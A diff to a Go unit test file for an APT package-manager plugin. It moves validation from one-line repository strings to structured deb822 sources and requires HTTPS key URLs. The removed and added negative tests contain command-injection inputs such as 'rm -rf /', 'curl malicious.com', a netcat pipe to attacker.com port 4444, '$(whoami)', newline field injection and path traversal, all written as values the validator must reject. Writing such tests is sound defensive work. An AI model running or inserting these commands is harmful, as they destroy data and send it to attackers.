@@ -224,69 +224,36 @@ var _ = Describe("APT Package Manager Unit Tests", func() {
 		})
 	})
 
-	Describe("Repository String Validation", func() {
-		Context("valid repository strings", func() {
-			validRepositories := []string{
-				"deb http://archive.ubuntu.com/ubuntu focal main",
-				"deb https://download.docker.com/linux/ubuntu focal stable",
-				"deb http://archive.canonical.com/ubuntu focal partner",
-				"deb https://apt.releases.hashicorp.com focal main",
-				"deb https://dl.yarnpkg.com/debian/ stable main",
-			}
+	Describe("APTSource Validation", func() {
+		const sampleFingerprint = "7F38BBB59D064DBCB3D84D725612B36462313325"
 
-			It("should accept valid APT repository strings", func() {
-				for _, repoString := range validRepositories {
-					err := plugin.ValidateAptRepo(repoString)
-					Expect(err).To(Not(HaveOccurred()), "Valid repository string should pass validation: %s", repoString)
+		Context("valid deb822 sources", func() {
+			It("should accept valid APT sources", func() {
+				validSources := []main.APTSource{
+					{Name: "ubuntu", URI: "http://archive.ubuntu.com/ubuntu", Suites: []string{"noble"}, Components: []string{"main"}, KeyURL: "https://example.com/key.gpg", KeyFingerprint: sampleFingerprint},
+					{Name: "docker", URI: "https://download.docker.com/linux/ubuntu", Suites: []string{"noble"}, Components: []string{"stable"}, Arch: []string{"amd64", "arm64"}, KeyURL: "https://download.docker.com/linux/ubuntu/gpg", KeyFingerprint: sampleFingerprint},
+					{Name: "typora", URI: "https://typora.io/linux", Suites: []string{"./"}, KeyURL: "https://typora.io/linux/public-key.asc", KeyFingerprint: sampleFingerprint},
+				}
+				for _, src := range validSources {
+					Expect(plugin.ValidateAPTSource(src)).To(Succeed(), "valid source should pass: %+v", src)
 				}
 			})
 		})
 
-		Context("malicious repository strings", func() {
-			maliciousRepositories := []string{
-				"deb http://example.com/repo; rm -rf / main",
-				"deb http://example.com/repo && curl malicious.com main",
-				"deb http://example.com/repo | nc attacker.com 4444 main",
-				"deb http://example.com/repo $(whoami) main",
-				"deb http://example.com/repo `malicious-command` main",
-				"deb http://example.com/repo main; evil-command",
-				"deb http://example.com/repo\nrm -rf /",
-				"deb http://example.com/repo main && backdoor",
-				"deb http://example.com/repo\x00null",
-				"deb http://example.com/repo\x01control",
-			}
-
-			It("should reject repository strings with command injection attempts", func() {
-				for _, repoString := range maliciousRepositories {
-					err := plugin.ValidateAptRepo(repoString)
-					Expect(err).To(HaveOccurred(), "Malicious repository string should be rejected: %s", repoString)
-					// Different validation errors are expected for different types of malicious content
-					Expect(err.Error()).To(SatisfyAny(
-						ContainSubstring("suspicious characters"),
-						ContainSubstring("invalid URL"),
-					))
+		Context("malicious or malformed sources", func() {
+			It("should reject injection attempts in name, URI, suites, and components", func() {
+				badSources := []main.APTSource{
+					{Name: "../evil", URI: "https://example.com/repo", Suites: []string{"stable"}, KeyURL: "https://example.com/key.gpg", KeyFingerprint: sampleFingerprint},
+					{Name: "a/b", URI: "https://example.com/repo", Suites: []string{"stable"}, KeyURL: "https://example.com/key.gpg", KeyFingerprint: sampleFingerprint},
+					{Name: "ok", URI: "https://example.com/repo; rm -rf /", Suites: []string{"stable"}, KeyURL: "https://example.com/key.gpg", KeyFingerprint: sampleFingerprint},
+					{Name: "ok", URI: "https://example.com/repo\nTypes: deb-src", Suites: []string{"stable"}, KeyURL: "https://example.com/key.gpg", KeyFingerprint: sampleFingerprint},
+					{Name: "ok", URI: "https://example.com/repo", Suites: []string{"stable\nComponents: bad"}, KeyURL: "https://example.com/key.gpg", KeyFingerprint: sampleFingerprint},
+					{Name: "ok", URI: "https://example.com/repo", Suites: []string{"stable"}, Components: []string{"main;evil"}, KeyURL: "https://example.com/key.gpg", KeyFingerprint: sampleFingerprint},
+					{Name: "ok", URI: "https://example.com/repo", Suites: []string{"stable"}, KeyURL: "http://example.com/key.gpg", KeyFingerprint: sampleFingerprint},
+					{Name: "ok", URI: "https://example.com/repo", Suites: []string{"stable"}, KeyURL: "https://example.com/key.gpg", KeyFingerprint: "short"},
 				}
-			})
-		})
-
-		Context("malformed repository strings", func() {
-			It("should reject repository strings without required keywords", func() {
-				invalidRepos := []string{
-					"invalid-format http://example.com/repo main",
-					"http://example.com/repo main", // Missing deb keyword
-					"deb",                          // Incomplete
-					"",                             // Empty
-					"random text without proper format",
-				}
-
-				for _, repoString := range invalidRepos {
-					err := plugin.ValidateAptRepo(repoString)
-					Expect(err).To(HaveOccurred(), "Invalid repository string should be rejected: %s", repoString)
-					Expect(err.Error()).To(SatisfyAny(
-						ContainSubstring("missing required keywords"),
-						ContainSubstring("repository string cannot be empty"),
-						ContainSubstring("repository string too short"),
-					))
+				for _, src := range badSources {
+					Expect(plugin.ValidateAPTSource(src)).To(HaveOccurred(), "invalid source should fail: %+v", src)
 				}
 			})
 		})
@@ -416,12 +383,12 @@ var _ = Describe("APT Package Manager Unit Tests", func() {
 		Context("valid key URLs", func() {
 			validURLs := []string{
 				"https://example.com/key.gpg",
-				"http://keyserver.ubuntu.com/key.asc",
+				"https://keyserver.ubuntu.com/key.asc",
 				"https://packages.microsoft.com/keys/microsoft.asc",
 				"https://download.docker.com/linux/ubuntu/gpg",
 			}
 
-			It("should accept valid HTTP/HTTPS URLs", func() {
+			It("should accept valid HTTPS URLs", func() {
 				for _, keyURL := range validURLs {
 					err := plugin.ValidateKeyURL(keyURL)
 					Expect(err).To(Not(HaveOccurred()), "Valid key URL should pass validation: %s", keyURL)
@@ -431,6 +398,7 @@ var _ = Describe("APT Package Manager Unit Tests", func() {
 
 		Context("invalid key URLs", func() {
 			invalidURLs := []string{
+				"http://example.com/key.gpg", // Plain HTTP rejected
 				"ftp://example.com/key.gpg",  // Invalid protocol
 				"file:///tmp/key.gpg",        // Invalid protocol
 				"javascript:alert('xss')",    // Invalid protocol
@@ -445,11 +413,11 @@ var _ = Describe("APT Package Manager Unit Tests", func() {
 					err := plugin.ValidateKeyURL(keyURL)
 					Expect(err).To(HaveOccurred(), "Invalid key URL should be rejected: %s", keyURL)
 					Expect(err.Error()).To(SatisfyAny(
-						ContainSubstring("only HTTP and HTTPS protocols are allowed"),
+						ContainSubstring("must use HTTPS"),
 						ContainSubstring("key URL cannot be empty"),
 						ContainSubstring("invalid URL format"),
 						ContainSubstring("URL must have a valid hostname"),
-						ContainSubstring("invalid characters"), // Some URLs may be rejected for containing invalid characters
+						ContainSubstring("invalid characters"),
 					))
 				}
 			})
@@ -479,43 +447,26 @@ var _ = Describe("APT Package Manager Unit Tests", func() {
 	Describe("Input Validation Integration", func() {
 		Context("validation method consistency", func() {
 			It("should have consistent validation behavior", func() {
-				// Test that validation methods are consistent
-				testPackage := "curl"
-				err := plugin.ValidatePackageName(testPackage)
-				Expect(err).To(Not(HaveOccurred()))
-
-				testRepo := "deb https://example.com/repo main"
-				err = plugin.ValidateAptRepo(testRepo)
-				Expect(err).To(Not(HaveOccurred()))
-
-				testPath := "/tmp/test.gpg"
-				err = plugin.ValidateFilePath(testPath)
-				Expect(err).To(Not(HaveOccurred()))
-
-				testURL := "https://example.com/key.gpg"
-				err = plugin.ValidateKeyURL(testURL)
-				Expect(err).To(Not(HaveOccurred()))
+				Expect(plugin.ValidatePackageName("curl")).To(Succeed())
+				Expect(plugin.ValidateAPTSource(main.APTSource{
+					Name:           "example",
+					URI:            "https://example.com/repo",
+					Suites:         []string{"stable"},
+					Components:     []string{"main"},
+					KeyURL:         "https://example.com/key.gpg",
+					KeyFingerprint: "7F38BBB59D064DBCB3D84D725612B36462313325",
+				})).To(Succeed())
+				Expect(plugin.ValidateFilePath("/tmp/test.gpg")).To(Succeed())
+				Expect(plugin.ValidateKeyURL("https://example.com/key.gpg")).To(Succeed())
 			})
 		})
 
 		Context("error message consistency", func() {
 			It("should provide consistent error message format", func() {
-				// Test error message consistency across validation methods
-				err := plugin.ValidatePackageName("")
-				Expect(err).To(HaveOccurred())
-				Expect(err.Error()).To(Not(BeEmpty()))
-
-				err = plugin.ValidateAptRepo("")
-				Expect(err).To(HaveOccurred())
-				Expect(err.Error()).To(Not(BeEmpty()))
-
-				err = plugin.ValidateFilePath("")
-				Expect(err).To(HaveOccurred())
-				Expect(err.Error()).To(Not(BeEmpty()))
-
-				err = plugin.ValidateKeyURL("")
-				Expect(err).To(HaveOccurred())
-				Expect(err.Error()).To(Not(BeEmpty()))
+				Expect(plugin.ValidatePackageName("")).To(HaveOccurred())
+				Expect(plugin.ValidateAPTSource(main.APTSource{})).To(HaveOccurred())
+				Expect(plugin.ValidateFilePath("")).To(HaveOccurred())
+				Expect(plugin.ValidateKeyURL("")).To(HaveOccurred())
 			})
 		})
 	})
@@ -536,23 +487,19 @@ var _ = Describe("APT Package Manager Unit Tests", func() {
 				}
 
 				for _, pattern := range injectionPatterns {
-					// Test each pattern in package names
-					err := plugin.ValidatePackageName("test" + pattern)
-					Expect(err).To(HaveOccurred(), "Package validation should reject injection pattern: %q", pattern)
+					Expect(plugin.ValidatePackageName("test"+pattern)).To(HaveOccurred(), "Package validation should reject: %q", pattern)
+					Expect(plugin.ValidateAPTSource(main.APTSource{
+						Name:           "test",
+						URI:            "https://example.com/repo" + pattern,
+						Suites:         []string{"stable"},
+						KeyURL:         "https://example.com/key.gpg",
+						KeyFingerprint: "7F38BBB59D064DBCB3D84D725612B36462313325",
+					})).To(HaveOccurred(), "Source validation should reject: %q", pattern)
 
-					// Test each pattern in repository strings (where applicable)
-					err = plugin.ValidateAptRepo("deb https://example.com/repo" + pattern + " main")
-					Expect(err).To(HaveOccurred(), "Repository validation should reject injection pattern: %q", pattern)
-
-					// Test each pattern in file paths (some patterns like \n and \r are currently allowed in file paths)
-					err = plugin.ValidateFilePath("/tmp/test" + pattern)
 					if pattern != "\n" && pattern != "\r" {
-						Expect(err).To(HaveOccurred(), "File path validation should reject injection pattern: %q", pattern)
+						Expect(plugin.ValidateFilePath("/tmp/test"+pattern)).To(HaveOccurred(), "File path validation should reject: %q", pattern)
 					}
-
-					// Test each pattern in URLs
-					err = plugin.ValidateKeyURL("https://example.com/key" + pattern)
-					Expect(err).To(HaveOccurred(), "URL validation should reject injection pattern: %q", pattern)
+					Expect(plugin.ValidateKeyURL("https://example.com/key"+pattern)).To(HaveOccurred(), "URL validation should reject: %q", pattern)
 				}
 			})
 		})
